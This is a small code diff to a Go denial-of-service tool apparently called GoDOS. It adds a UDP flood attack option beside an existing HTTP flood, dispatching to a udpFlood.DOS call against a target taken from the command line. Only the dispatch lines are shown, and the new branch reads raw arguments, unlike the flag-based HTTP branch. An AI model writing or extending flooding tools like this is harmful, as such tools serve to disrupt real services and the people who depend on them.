@@ -6,6 +6,7 @@ import (
 	"os"
 
 	"github.com/cowsaymoe/GoDOS/pkg/httpFlood"
+	udpFlood "github.com/cowsaymoe/GoDOS/pkg/udp_flood"
 )
 
 func main() {
@@ -21,6 +22,8 @@ func main() {
 	// check for attack type
 	if *attackmethod == "HTTP" {
 		httpFlood.HTTPflood(*target, *httpmethod, *requests, *reqsize)
+	} else if os.Args[1] == "udp" {
+		udpFlood.DOS(os.Args[2], 6)
 	} else {
 		print("Invalid attack type")
 		os.Exit(1)
